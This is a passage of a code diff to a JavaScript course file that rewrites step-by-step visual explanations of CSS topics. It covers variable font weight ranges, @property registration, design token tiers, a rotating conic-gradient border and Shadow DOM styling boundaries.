+                    stage: rowHTML("weights", [{ t: "380", c: "is-done" }, { t: "450", c: "is-done" }, { t: "540", c: "is-done" }, { t: "650", c: "is-done" }, { t: "700", c: "is-done" }]),
+                    note: "Now any value renders from real outlines, for example <code>380</code> for body text in dark mode or <code>540</code> for labels.",
+                },
+                {
+                    stage: factRow("without the range", [{ t: "h2 needs 700" }, { t: "only 400 declared", c: "is-bad" }, { t: "faux bold smear", c: "is-bad" }]),
+                    note: "The trap: with only <code>400</code> declared, the browser fakes bold by smearing glyphs. <code>font-synthesis: none</code> forbids faking.",
+                },
+                {
+                    stage: stackHTML(factRow("font-weight 400 -> 700", [{ t: "glyphs get wider", c: "is-bad" }]), factRow("GRAD axis", [{ t: "strokes thicker, same width", c: "is-done" }])),
+                    note: "Heavier weight widens text and nudges neighbouring tabs. The <code>GRAD</code> axis thickens strokes without changing the advance width.",
+                },
+                {
+                    stage: stackHTML(factRow("proportional", [{ t: "1 narrow, 8 wide: jitter", c: "is-bad" }]), factRow("tabular-nums", [{ t: "equal digit widths", c: "is-done" }, { t: "slashed-zero", c: "is-done" }])),
+                    note: "<code>font-variant-numeric: tabular-nums slashed-zero</code> keeps live prices still and tells <code>0</code> from <code>O</code>.",
+                },
+                {
+                    stage: shards({ 0: "is-active", 1: "is-dim", 2: "is-dim" }, { 0: "0000+", 2: "0400+", 1: "0370+" }),
+                    note: "Split the font into <code>@font-face</code> blocks with the same family name and a different <code>unicode-range</code> each.",
+                },
+                {
+                    stage: shards({ 0: "is-done", 1: "is-dim", 2: "is-dim" }, { 0: "loaded", 1: "0 req", 2: "0 req" }),
+                    note: "An English page uses only Latin characters, so only the Latin shard (about <code>22KB</code> instead of <code>180KB</code>) is requested.",
+                },
+                {
+                    stage: factRow("recipe", [{ t: "one variable file", c: "is-done" }, { t: "100 900", c: "is-done" }, { t: "tabular-nums", c: "is-done" }, { t: "unicode-range", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Declare the full axis range, forbid faux styles, use OpenType features for data, and let <code>unicode-range</code> load only what the page needs.",
                 },
             ]);
         },
     };
 
     VIZ["q37-var-font-axes"] = {
-        title: "Variable Font Debugging: Single-Weight Faux-Bold Bug vs 100 900 + Zero-Jitter Tab",
-        legend: [["lg-out", "faux-bold smear + 6px shift"], ["lg-done", "true vector weight + 0px shift"]],
+        title: "Variable Font Debugging: Faux Bold + Tab Jitter vs 100 900 + Reserved Width",
+        legend: [["lg-out", "faux bold / shift"], ["lg-done", "true weight / no shift"], ["lg-act", "current step"]],
         options: [
             { value: "clean", label: "Optimal: font-weight: 100 900 + ::after Width Reservation" },
             { value: "faux", label: "Baseline Bug: @font-face { font-weight: 400 } + Active 700" },
         ],
         build(opt = "clean") {
+            const tabs = (w1, l1, s1, x2, s2) =>
+                layoutStageSVG(760, 124, "nav tabs", [
+                    { x: 40, y: 38, w: w1, h: 52, label: l1, state: s1 },
+                    { x: x2, y: 38, w: 150, h: 52, label: "Clusters", state: s2 },
+                ]);
             if (opt === "faux") {
+                const face = ["@font-face {", '  src: url("inter-var.woff2") format("woff2");', "  font-weight: 400;", "}"];
                 return trace([
                     {
-                        stage: rowHTML("@font-face Bug", [{ t: "src: url('inter-var.woff2'); font-weight: 400; (missing 100 900 range!)", c: "is-out" }]),
-                        note: "Listing single <code>font-weight: 400</code> tells the browser this file ONLY supports weight 400!",
+                        stage: codeHTML(face, { 2: "is-act" }),
+                        note: "The site loads a variable font file, but <code>@font-face</code> declares a single weight.",
                     },
                     {
-                        stage: rowHTML("Heading Render", [{ t: "h2 { font-weight: 700 } -> Browser algorithmically double-stamps 400 (FAUX BOLD)!", c: "is-out" }]),
-                        note: "Despite downloading a variable font, every bold heading renders blurry synthetic faux-bold smears!",
+                        stage: stackHTML(codeHTML(face, { 2: "is-out" }), factRow("browser believes", [{ t: "this face only has 400", c: "is-bad" }])),
+                        note: "The descriptor is a promise to the browser. It now believes the file has no other weight.",
                     },
                     {
-                        stage: rowHTML("Nav Tab Click", [{ t: ".tab.is-active { font-weight: 700 } widens 'Overview' +6px -> shifts 'Clusters'!", c: "is-out" }]),
-                        note: "Changing weight on horizontal flex items shifts every sibling tab sideways on click.",
+                        stage: factRow("body text 400", [{ t: "matches the face", c: "is-done" }]),
+                        note: "Body text at <code>400</code> looks correct, so the bug is easy to miss.",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Declare font-weight: 100 900 + font-synthesis: none + reserve bold box width", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Variable fonts require two-number range descriptors (<code>100 900</code>) inside <code>@font-face</code>.",
+                        stage: factRow("h2 asks for 700", [{ t: "no 700 available", c: "is-cmp" }, { t: "faux bold: glyphs smeared", c: "is-bad" }]),
+                        note: "For the heading the browser draws the <code>400</code> shapes thicker by itself. The result looks blurry.",
+                    },
+                    {
+                        stage: tabs(150, "Overview 400", "n-act", 196, "n-idle"),
+                        note: "Now the navigation. <code>Overview</code> is not yet bold and <code>Clusters</code> starts right after it.",
+                    },
+                    {
+                        stage: tabs(186, "Overview 700", "n-out", 232, "n-out"),
+                        note: "The active tab switches to <code>700</code>. Its text becomes <code>6px</code> wider and pushes <code>Clusters</code> sideways (drawn enlarged).",
+                    },
+                    {
+                        stage: factRow("two bugs", [{ t: "faux bold", c: "is-bad" }, { t: "6px tab shift", c: "is-bad" }]),
+                        note: "One comes from the wrong descriptor, the other from changing the width of a flex item on click.",
+                    },
+                    {
+                        stage: factRow("fix", [{ t: "100 900", c: "is-done" }, { t: "font-synthesis: none", c: "is-done" }, { t: "reserve bold width", c: "is-done" }]),
+                        note: "<b>Conclusion.</b> A variable font needs a two-number range such as <code>font-weight: 100 900</code> in <code>@font-face</code>, or bold is faked.",
                     },
                 ]);
             }
+            const face = ["@font-face {", "  font-weight: 100 900;", "  font-display: swap;", "}"];
+            const after = [".nav-tab::after {", '  content: attr(data-label) / "";', "  font-weight: 650;", "  block-size: 0; overflow: hidden; visibility: hidden;", "}"];
             return trace([
                 {
-                    stage: rowHTML("1. Range Descriptor", [{ t: "@font-face { font-weight: 100 900; font-display: swap }", c: "is-done" }]),
-                    note: "Step 1: Two-value <code>100 900</code> unlocks true designer-drawn vector interpolation across every weight.",
+                    stage: factRow("bugs", [{ t: "faux bold h2", c: "is-bad" }, { t: "tab shift on activate", c: "is-bad" }]),
+                    note: "Two fixes are needed: give the browser the real weight range, and stop the tabs changing width.",
                 },
                 {
-                    stage: rowHTML("2. Ban Faux Synthesis", [{ t: "font-synthesis: none -> guarantees zero algorithmic smearing", c: "is-done" }]),
-                    note: "Step 2: <code>font-synthesis: none</code> prevents accidental faux bold or faux oblique distortion.",
+                    stage: codeHTML(face, { 1: "is-done" }),
+                    note: "Fix 1: <code>font-weight: 100 900</code>. Headings now use the true outlines from the file.",
                 },
                 {
-                    stage: rowHTML("3. Zero-Jitter Tab Cell", [{ t: ".nav-tab::after { content: attr(data-label) / ''; font-weight: 650; block-size: 0 }", c: "is-done" }]),
-                    note: "Step 3: Invisible 0-height <code>650</code>-weight <code>::after</code> pre-reserves the exact bold width from frame 1!",
+                    stage: stackHTML(codeHTML([".nav-tab { font-synthesis: none; }"], { 0: "is-done" }), factRow("faking", [{ t: "forbidden", c: "is-done" }])),
+                    note: "<code>font-synthesis: none</code> makes sure the browser never smears or slants glyphs by itself.",
                 },
                 {
-                    stage: rowHTML("Active Tab Toggle", [{ t: "450 -> 650 weight transition causes 0.00px horizontal shift on neighbor tabs!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Full variable axis ranges plus bold-box reservation keep navigation typography crisp and rock-steady.",
+                    stage: stackHTML(codeHTML(after, { 1: "is-act", 2: "is-act" }), factRow("::after", [{ t: "bold copy of the label", c: "is-act" }])),
+                    note: "Fix 2: each tab draws an extra copy of its own label at weight <code>650</code> from <code>data-label</code>.",
+                },
+                {
+                    stage: stackHTML(codeHTML(after, { 3: "is-done" }), factRow("::after takes", [{ t: "width: bold", c: "is-done" }, { t: "height: 0", c: "is-done" }])),
+                    note: "The copy has zero height and is hidden, so only its <b>width</b> counts. The tab is as wide as its bold form from the start.",
+                },
+                {
+                    stage: tabs(186, "Overview 450", "n-idle", 232, "n-idle"),
+                    note: "Resting state: the label is at <code>450</code> inside a box already sized for <code>650</code>.",
+                },
+                {
+                    stage: tabs(186, "Overview 650", "n-done", 232, "n-done"),
+                    note: "Activated: the label grows to <code>650</code> inside the reserved box. <code>Clusters</code> stays exactly where it was.",
+                },
+                {
+                    stage: factRow("alternative", [{ t: "font with a GRAD axis", c: "is-act" }, { t: "thicker, same width", c: "is-done" }]),
+                    note: "With a font that has a <code>GRAD</code> axis (for example Roboto Flex), strokes thicken without any width change.",
+                },
+                {
+                    stage: factRow("result", [{ t: "true bold", c: "is-done" }, { t: "0px shift", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Declare the full axis range and reserve the bold width, and headings stay crisp while the navigation stays still.",
                 },
             ]);
         },
     };
 
     VIZ["t38-at-property-tokens"] = {
-        title: "Houdini @property Type Registration & 3-Tier Design Token Architecture",
-        legend: [["lg-done", "typed & smoothly interpolated"], ["lg-act", "semantic theme switch"]],
+        title: "@property Type Registration & 3-Tier Design Tokens",
+        legend: [["lg-done", "typed / stable"], ["lg-act", "current step"], ["lg-out", "rejected"]],
         build() {
+            const reg = ["@property --border-angle {", "  syntax: '<angle>';", "  inherits: false;", "  initial-value: 0deg;", "}"];
+            const tiers = (marks) =>
+                codeHTML(["--p-slate-50: #f8fafc;  --p-slate-900: #0f172a;      /* Tier 1 */", "--surface-panel: light-dark(var(--p-slate-50), var(--p-slate-900)); /* Tier 2 */", ".ds-panel { background: var(--panel-bg, var(--surface-panel)); }   /* Tier 3 */"], marks);
             return trace([
                 {
-                    stage: rowHTML("1. @property Registration", [{ t: "@property --border-angle { syntax: '<angle>'; inherits: false; initial-value: 0deg }", c: "is-act" }]),
-                    note: "Registering <code>&lt;angle&gt;</code> turns an untyped string token into an interpolatable numeric angle, while <code>inherits: false</code> skips subtree re-cascade!",
+                    stage: factRow("--spin: 0deg", [{ t: "just a string of tokens", c: "is-cmp" }, { t: "cannot be interpolated", c: "is-bad" }]),
+                    note: "A plain custom property has no type. The browser does not know that <code>0deg</code> is an angle.",
                 },
                 {
-                    stage: rowHTML("2. Tier 1 (Primitives)", [{ t: "--p-slate-50: #f8fafc | --p-slate-900: #0f172a | --p-teal-400: #2dd4bf", c: "is-done" }]),
-                    note: "Tier 1 Primitives hold raw palette options — components <b>never</b> reference Tier 1 directly!",
+                    stage: codeHTML(reg, { 1: "is-act" }),
+                    note: "<code>@property</code> registers it. <code>syntax: '&lt;angle&gt;'</code> gives it a type, so it can now animate smoothly.",
                 },
                 {
-                    stage: rowHTML("3. Tier 2 (Semantics)", [{ t: "--surface-panel: light-dark(var(--p-slate-50), var(--p-slate-900))", c: "is-act" }]),
-                    note: "Tier 2 Semantic tokens map intent — switching themes remaps ONLY Tier 2!",
+                    stage: stackHTML(codeHTML(reg, { 2: "is-act" }), factRow("children", [{ t: "no update propagated", c: "is-done" }])),
+                    note: "<code>inherits: false</code> keeps changes on this element, so descendants do not need a style recalculation.",
                 },
                 {
-                    stage: rowHTML("4. Tier 3 (Components)", [{ t: ".ds-panel { background: var(--panel-bg, var(--surface-panel)) }", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Three-tier token indirection re-themes 200 components without editing component CSS, while <code>@property</code> enables gradient/counter motion.",
+                    stage: stackHTML(codeHTML(reg, { 3: "is-act" }), factRow("--border-angle: banana", [{ t: "invalid", c: "is-bad" }, { t: "uses 0deg", c: "is-done" }])),
+                    note: "An invalid value falls back to <code>initial-value</code> (with <code>inherits: false</code>), not to an earlier declaration. Use absolute values such as <code>0deg</code> or <code>0px</code>.",
+                },
+                {
+                    stage: tiers({ 0: "is-act" }),
+                    note: "Now the token tiers. <b>Tier 1</b> primitives name raw values. Components never use them directly.",
+                },
+                {
+                    stage: tiers({ 0: "is-done", 1: "is-act" }),
+                    note: "<b>Tier 2</b> semantic tokens say what a value is for, such as <code>--surface-panel</code>, and point to primitives.",
+                },
+                {
+                    stage: tiers({ 0: "is-done", 1: "is-done", 2: "is-act" }),
+                    note: "<b>Tier 3</b> component tokens such as <code>--panel-bg</code> are optional override hooks with a semantic fallback.",
+                },
+                {
+                    stage: stackHTML(factRow("theme", [{ t: "dark", c: "is-act" }]), factRow("--surface-panel", [{ t: "#0f172a", c: "is-done" }]), factRow("component CSS", [{ t: "unchanged", c: "is-done" }])),
+                    note: "In a dark scheme <code>light-dark()</code> resolves to <code>--p-slate-900</code>. The panel rule stays the same.",
+                },
+                {
+                    stage: stackHTML(factRow("theme", [{ t: "light", c: "is-act" }]), factRow("--surface-panel", [{ t: "#f8fafc", c: "is-done" }]), factRow("component CSS", [{ t: "unchanged", c: "is-done" }])),
+                    note: "Switch to light and it resolves to <code>--p-slate-50</code>. Only the semantic tier decides what changes.",
+                },
+                {
+                    stage: factRow("system", [{ t: "typed values", c: "is-done" }, { t: "3 tiers", c: "is-done" }, { t: "theme in Tier 2 only", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> <code>@property</code> makes a custom property typed and animatable; three token tiers let themes change without editing components.",
                 },
             ]);
         },
@@ -3984,48 +4246,89 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["q38-typed-gradient-spin"] = {
         title: "Rotating Conic-Gradient Border: Untyped Snap vs @property --border-angle",
-        legend: [["lg-out", "frozen discrete 50% snap!"], ["lg-done", "smooth 0..360deg GPU interpolation"]],
+        legend: [["lg-out", "discrete jump, no visible motion"], ["lg-done", "smooth 0 to 360deg"], ["lg-act", "current step"]],
         options: [
             { value: "typed", label: "Optimal: @property --border-angle (<angle>, inherits: false)" },
             { value: "untyped", label: "Baseline Bug: Untyped --border-angle: 0deg -> 360deg" },
         ],
         build(opt = "typed") {
+            const times = ["0s", "1s", "2s", "3s", "4s"];
+            const clock = (values, marks) => stackHTML(rowHTML("--border-angle over time", []), cellsHTML(values, marks, times));
             if (opt === "untyped") {
+                const css = [".ai-card { --border-angle: 0deg;", "  background: conic-gradient(from var(--border-angle), ...);", "  animation: borderSpin 4s linear infinite; }", "@keyframes borderSpin { to { --border-angle: 360deg; } }"];
+                const q = ["?", "?", "?", "?", "?"];
                 return trace([
                     {
-                        stage: rowHTML("Untyped Token", [{ t: "--border-angle: 0deg (parsed as opaque string '0deg', NOT an angle!)", c: "is-out" }]),
-                        note: "Without <code>@property</code>, CSS treats custom properties inside <code>conic-gradient()</code> as un-interpolatable strings.",
+                        stage: codeHTML(css),
+                        note: "The plan: animate <code>--border-angle</code> from <code>0deg</code> to <code>360deg</code> in <code>4s</code> so the gradient border orbits the card.",
                     },
                     {
-                        stage: cellsHTML(["t=0%: '0deg'", "t=49%: '0deg'", "t=50%: SNAPS to '360deg'!", "t=100%: '360deg'"], { 1: "is-out", 2: "is-out" }),
-                        note: "Discrete animation snaps at <code>50%</code> from <code>0deg</code> directly to <code>360deg</code>!",
+                        stage: stackHTML(codeHTML(css, { 0: "is-act" }), factRow("type", [{ t: "none: opaque tokens", c: "is-bad" }])),
+                        note: "Without <code>@property</code> the value is only text. The browser cannot calculate anything between <code>0deg</code> and <code>360deg</code>.",
                     },
                     {
-                        stage: rowHTML("Visual Output", [{ t: "0deg === 360deg on a circle -> border appears 100% FROZEN!", c: "is-out" }]),
-                        note: "Because <code>0deg</code> and <code>360deg</code> render identically, zero rotation is visible on screen!",
+                        stage: clock(q, { 0: "is-active" }),
+                        note: "Such values animate <b>discretely</b>: they jump once, at the halfway point. Follow the angle over one cycle.",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Register @property --border-angle with syntax: '<angle>' and inherits: false", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Animating custom properties inside gradients or counters requires Houdini <code>@property</code> registration.",
+                        stage: clock(["0°", "0°", "?", "?", "?"], { 0: "is-dim", 1: "is-out" }),
+                        note: "At <code>1s</code> (25%) the value is still <code>0deg</code>, not <code>90deg</code>.",
+                    },
+                    {
+                        stage: clock(["0°", "0°", "360°", "?", "?"], { 0: "is-dim", 1: "is-out", 2: "is-out" }),
+                        note: "At <code>2s</code> (50%) it jumps straight to <code>360deg</code>.",
+                    },
+                    {
+                        stage: clock(["0°", "0°", "360°", "360°", "360°"], { 1: "is-out", 2: "is-out", 3: "is-out" }),
+                        note: "It stays there until the cycle ends. There are only two values: <code>0deg</code> and <code>360deg</code>.",
+                    },
+                    {
+                        stage: factRow("on screen", [{ t: "0deg looks the same as 360deg", c: "is-bad" }, { t: "border looks frozen", c: "is-bad" }]),
+                        note: "Both angles draw the identical picture, so the user sees no motion at all.",
+                    },
+                    {
+                        stage: factRow("fix", [{ t: "@property --border-angle", c: "is-done" }, { t: "syntax: '<angle>'", c: "is-done" }]),
+                        note: "<b>Conclusion.</b> A custom property used inside a gradient must be registered with <code>@property</code>, or it cannot be interpolated.",
                     },
                 ]);
             }
+            const reg = ["@property --border-angle {", "  syntax: '<angle>';", "  inherits: false;", "  initial-value: 0deg;", "}"];
             return trace([
                 {
-                    stage: rowHTML("1. Register <angle>", [{ t: "@property --border-angle { syntax: '<angle>'; inherits: false; initial-value: 0deg }", c: "is-act" }]),
-                    note: "Step 1: Browser now knows <code>--border-angle</code> is a typed angle and avoids cascading updates to child nodes.",
+                    stage: codeHTML(reg, { 1: "is-act" }),
+                    note: "Register the property first. <code>syntax: '&lt;angle&gt;'</code> tells the browser it can calculate in-between values.",
                 },
                 {
-                    stage: cellsHTML(["0ms: 0deg", "1000ms: 90deg", "2000ms: 180deg", "3000ms: 270deg", "4000ms: 360deg"], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-done" }),
-                    note: "Step 2: <code>@keyframes</code> interpolates smoothly through every degree around the card perimeter!",
+                    stage: stackHTML(codeHTML(reg, { 2: "is-act" }), factRow("<h3>, <p> inside", [{ t: "not restyled each frame", c: "is-done" }])),
+                    note: "<code>inherits: false</code> stops the changing angle from dirtying the card's children on every frame.",
                 },
                 {
-                    stage: rowHTML("3. Wrapper-Free Border", [{ t: "linear-gradient(#11151a) padding-box, conic-gradient(from var(--border-angle)...) border-box", c: "is-done" }]),
-                    note: "Step 3: Dual <code>padding-box</code> + <code>border-box</code> backgrounds with <code>border: 1.5px solid transparent</code> draw the rim with zero extra DOM divs.",
+                    stage: clock(["0°", "90°", "?", "?", "?"], { 0: "is-done", 1: "is-active" }),
+                    note: "The same <code>4s</code> linear animation now interpolates: at <code>1s</code> the angle is <code>90deg</code>.",
                 },
                 {
-                    stage: rowHTML("Reduced-Motion Guard", [{ t: "Wrapped in @media (prefers-reduced-motion: no-preference) -> calm static rim when reduced", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Typed <code>@property</code> with <code>inherits: false</code> unlocks smooth, low-overhead gradient and integer counter animations.",
+                    stage: clock(["0°", "90°", "180°", "?", "?"], { 0: "is-done", 1: "is-done", 2: "is-active" }),
+                    note: "At <code>2s</code> it is <code>180deg</code>. The bright part of the gradient is now on the opposite side.",
+                },
+                {
+                    stage: clock(["0°", "90°", "180°", "270°", "360°"], { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-done" }),
+                    note: "It passes <code>270deg</code> and reaches <code>360deg</code>, which joins <code>0deg</code> seamlessly in the next cycle.",
+                },
+                {
+                    stage: codeHTML(["border: 1.5px solid transparent;", "background:", "  linear-gradient(#11151a, #11151a) padding-box,", "  conic-gradient(from var(--border-angle), ...) border-box;"], { 2: "is-done", 3: "is-act" }),
+                    note: "Two backgrounds draw the rim: a solid one covers the inside, the conic one shows only in the transparent border. No wrapper element.",
+                },
+                {
+                    stage: codeHTML(["@media (prefers-reduced-motion: no-preference) {", "  .ai-card { animation: borderSpin 4s linear infinite; }", "}"], { 0: "is-done" }),
+                    note: "The animation is added only when the user has not asked to reduce motion. Otherwise the rim is static.",
+                },
+                {
+                    stage: factRow("cost", [{ t: "repaints every frame", c: "is-cmp" }, { t: "one card: fine", c: "is-done" }, { t: "whole grid: rotate with transform", c: "is-act" }]),
+                    note: "This runs on the main thread and repaints the card each frame. For many cards, rotate a pseudo-element with <code>transform</code> instead.",
+                },
+                {
+                    stage: factRow("result", [{ t: "typed angle", c: "is-done" }, { t: "smooth orbit", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> <code>@property</code> with <code>syntax: '&lt;angle&gt;'</code> and <code>inherits: false</code> gives a smooth rotating border in pure CSS.",
                 },
             ]);
         },
@@ -4033,159 +4336,280 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     VIZ["t39-shadow-dom-architecture"] = {
         title: "Shadow DOM Style Firewall: What Stops vs What Crosses #shadow-root",
-        legend: [["lg-out", "blocked at shadow boundary"], ["lg-done", "intentional public contract"]],
+        legend: [["lg-out", "blocked at the boundary"], ["lg-done", "intentional public contract"], ["lg-act", "current step"]],
         build() {
+            const fire = (outer, inner) => panesHTML([{ title: "outer page CSS", items: outer }, { title: "<acme-alert> #shadow-root", items: inner }]);
+            const kept = { text: "internal button: unchanged", cls: "is-done" };
             return trace([
                 {
-                    stage: panesHTML([
-                        { title: "Outer Global CSS", items: [{ text: "button { background: red }", cls: "is-out" }, { text: ".title { font-size: 40px }", cls: "is-out" }] },
-                        { title: "Inside <acme-alert> #shadow-root", items: [{ text: "Internal <button> UNTOUCHED!", cls: "is-done" }, { text: "Internal .title UNTOUCHED!", cls: "is-done" }] },
-                    ]),
-                    note: "Firewall Rule 1: Global tag and class selectors stop dead at the <code>#shadow-root</code> boundary — zero accidental leaks in or out!",
+                    stage: panesHTML([{ title: "outer page", items: ["<acme-alert>"] }, { title: "#shadow-root", items: ["<div class=body>", "<slot>", "<button part=dismiss>"] }]),
+                    note: "<code>attachShadow()</code> gives the element a private tree with its own stylesheet. Test what can cross the boundary.",
                 },
                 {
-                    stage: rowHTML("Pierces Cleanly #1", [{ t: "Inherited properties & --custom-properties (acme-alert { --alert-accent: #2dd4bf })", c: "is-done" }]),
-                    note: "Contract 1: Inherited typography and CSS <code>--custom-properties</code> flow straight through into Shadow DOM naturally!",
+                    stage: fire([{ text: "button { background: red }", cls: "is-out" }], [kept]),
+                    note: "A global <b>tag</b> selector does not reach inside. The internal button stays as designed.",
                 },
                 {
-                    stage: rowHTML("Pierces Cleanly #2", [{ t: "<button part='dismiss'> styled externally via acme-alert::part(dismiss)", c: "is-done" }]),
-                    note: "Contract 2: <code>::part(dismiss)</code> styles ONLY internal nodes explicitly published via <code>part=\"dismiss\"</code>.",
+                    stage: fire([{ text: ".title { font-size: 40px }", cls: "is-out" }], [{ text: "internal .title: unchanged", cls: "is-done" }]),
+                    note: "A global <b>class</b> selector is blocked too, and internal styles do not leak out to the page.",
                 },
                 {
-                    stage: rowHTML("Mandatory :host Guard", [{ t: ":host { display: flex } + :host([hidden]) { display: none !important } + adoptedStyleSheets", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Shadow DOM + <code>adoptedStyleSheets</code> + <code>--tokens</code> + <code>::part()</code> + <code>:host([hidden])</code> build bulletproof design-system primitives.",
+                    stage: fire([{ text: "color; font-family", cls: "is-done" }], [{ text: "text inherits them", cls: "is-done" }]),
+                    note: "<b>Inherited</b> properties do pass through, so the component picks up the page's typography.",
+                },
+                {
+                    stage: fire([{ text: "acme-alert { --alert-accent: #2dd4bf }", cls: "is-done" }], [{ text: "var(--alert-accent, #f59e0b)", cls: "is-done" }]),
+                    note: "Custom properties inherit as well. They are the theming API: <code>--alert-accent</code> replaces the default.",
+                },
+                {
+                    stage: fire([{ text: "acme-alert::part(dismiss)", cls: "is-done" }], [{ text: "<button part=dismiss>: styled", cls: "is-done" }, { text: "other nodes: private", cls: "is-act" }]),
+                    note: "<code>::part(dismiss)</code> reaches only a node that was published with <code>part=\"dismiss\"</code>.",
+                },
+                {
+                    stage: fire([{ text: "<h3 slot=title> (light DOM)", cls: "is-act" }], [{ text: "::slotted([slot=title]) { margin: 0 }", cls: "is-done" }]),
+                    note: "Projected content stays in the page. The shadow sheet can style its top-level element with <code>::slotted()</code>, not the elements nested inside it.",
+                },
+                {
+                    stage: codeHTML([":host { display: flex; }", ":host([hidden]) { display: none !important; }"], { 0: "is-act", 1: "is-done" }),
+                    note: "<code>:host</code> styles the element itself. Because it beats the browser's <code>[hidden]</code> rule, the second line is mandatory.",
+                },
+                {
+                    stage: factRow("1,000 instances", [{ t: "adoptedStyleSheets = [sheet]", c: "is-act" }, { t: "1 parsed sheet", c: "is-done" }]),
+                    note: "A constructed <code>CSSStyleSheet</code> is shared by all instances instead of copying a <code>&lt;style&gt;</code> tag into each.",
+                },
+                {
+                    stage: factRow("public API", [{ t: "--tokens", c: "is-done" }, { t: "::part()", c: "is-done" }, { t: "slots", c: "is-done" }, { t: ":host([hidden])", c: "is-done" }]),
+                    note: "<b>Conclusion.</b> Shadow DOM blocks selectors in both directions and leaves a small contract open: inherited values, custom properties, parts and slots.",
                 },
             ]);
         },
     };
 
     VIZ["q39-shadow-encapsulation"] = {
-        title: "Web Component Bug: Broken <acme-alert hidden> vs :host([hidden]) + ::part()",
-        legend: [["lg-out", "hidden broken / unstylable"], ["lg-done", "encapsulated & hidden-safe"]],
+        title: "Web Component Bug: <acme-alert hidden> Still Visible vs :host([hidden]) + ::part()",
+        legend: [["lg-out", "hidden broken / unstylable"], ["lg-done", "encapsulated and correct"], ["lg-act", "current step"]],
         options: [
             { value: "guarded", label: "Optimal: :host([hidden]) { display:none !important } + part='dismiss'" },
             { value: "bug", label: "Baseline Bug: Bare :host { display: flex }" },
         ],
         build(opt = "guarded") {
             if (opt === "bug") {
+                const sheet = codeHTML([":host {", "  display: flex;", "  gap: 12px;", "}"], { 1: "is-act" });
+                const use = "<acme-alert hidden>Quota warning</acme-alert>";
                 return trace([
                     {
-                        stage: rowHTML("Shadow Stylesheet", [{ t: ":host { display: flex; gap: 12px }", c: "is-act" }]),
-                        note: "Component author sets <code>:host { display: flex }</code> so the custom element lays out horizontally.",
+                        stage: sheet,
+                        note: "The component author writes <code>:host { display: flex }</code> so the alert lays out in a row.",
                     },
                     {
-                        stage: rowHTML("App Consumer Writes", [{ t: "<acme-alert hidden>Quota warning</acme-alert>", c: "is-act" }]),
-                        note: "Consumer adds standard HTML <code>hidden</code> expecting the alert to disappear.",
+                        stage: codeHTML([use], { 0: "is-act" }),
+                        note: "An app developer adds the standard <code>hidden</code> attribute and expects the alert to disappear.",
                     },
                     {
-                        stage: rowHTML("Cascade Surprise!", [{ t: "Author :host { display: flex } BEATS User-Agent [hidden] { display: none } -> STILL VISIBLE!", c: "is-out" }]),
-                        note: "Because Author styles beat User-Agent styles, <code>:host { display: flex }</code> overrides <code>[hidden]</code> and leaves the closed alert on screen!",
+                        stage: factRow("browser default", [{ t: "[hidden] { display: none }", c: "is-act" }]),
+                        note: "<code>hidden</code> works only through a rule in the <b>user-agent</b> stylesheet.",
                     },
                     {
-                        stage: rowHTML("fix", [{ t: "Add :host([hidden]) { display: none !important } to every custom element!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Every Shadow DOM stylesheet declaring <code>:host { display: ... }</code> must explicitly honor <code>:host([hidden])</code>.",
+                        stage: stackHTML(factRow("user agent", [{ t: "display: none", c: "is-out" }]), factRow("author :host", [{ t: "display: flex (wins)", c: "is-done" }])),
+                        note: "Any author declaration beats the user-agent one, so <code>display: flex</code> wins.",
+                    },
+                    {
+                        stage: factRow("on screen", [{ t: "alert still visible", c: "is-bad" }]),
+                        note: "Bug 1: the attribute is there, but the alert is still shown.",
+                    },
+                    {
+                        stage: stackHTML(codeHTML([".app acme-alert button {", "  border-radius: 999px;", "}"], { 0: "is-out" }), factRow("internal button", [{ t: "not matched", c: "is-bad" }])),
+                        note: "Bug 2: a consumer tries to round the dismiss button. Outer selectors cannot cross the shadow boundary, so nothing happens and no error is shown.",
+                    },
+                    {
+                        stage: factRow("missing", [{ t: ":host([hidden]) guard", c: "is-bad" }, { t: "part='...' hook", c: "is-bad" }]),
+                        note: "The component forgot two parts of its contract: honouring <code>hidden</code> and publishing a styling hook.",
+                    },
+                    {
+                        stage: codeHTML([":host([hidden]) { display: none !important; }", '<button part="dismiss">Close</button>'], { 0: "is-done", 1: "is-done" }),
+                        note: "<b>Conclusion.</b> Every shadow stylesheet that sets <code>:host { display: ... }</code> must also hide <code>:host([hidden])</code>.",
                     },
                 ]);
             }
+            const sheet = [":host { display: flex; gap: 0.75rem;", "  --_accent: var(--alert-accent, #f59e0b); }", ":host([hidden]) { display: none !important; }"];
             return trace([
                 {
-                    stage: rowHTML("1. Honor [hidden]", [{ t: ":host([hidden]) { display: none !important } -> <acme-alert hidden> vanishes!", c: "is-done" }]),
-                    note: "Step 1: Explicit <code>:host([hidden])</code> restores native HTML <code>hidden</code> semantics cleanly.",
+                    stage: factRow("bugs", [{ t: "hidden ignored", c: "is-bad" }, { t: "button unstylable", c: "is-bad" }]),
+                    note: "Both fixes are made inside the component, so every consumer gets them.",
                 },
                 {
-                    stage: rowHTML("2. Token Theming", [{ t: "acme-alert { --alert-accent: #2dd4bf } -> pierces shadow root cleanly", c: "is-done" }]),
-                    note: "Step 2: Semantic custom properties theme colors and spacing without exposing internal DOM tags.",
+                    stage: codeHTML(sheet, { 2: "is-act" }),
+                    note: "Fix 1: add a <code>:host([hidden])</code> rule that sets <code>display: none</code>.",
                 },
                 {
-                    stage: rowHTML("3. Authorized Part Hook", [{ t: "acme-alert::part(dismiss) { border-radius: 999px } -> styles <button part='dismiss'>", c: "is-done" }]),
-                    note: "Step 3: <code>::part(dismiss)</code> lets consumers customize the button shape while internal wrappers stay free to refactor.",
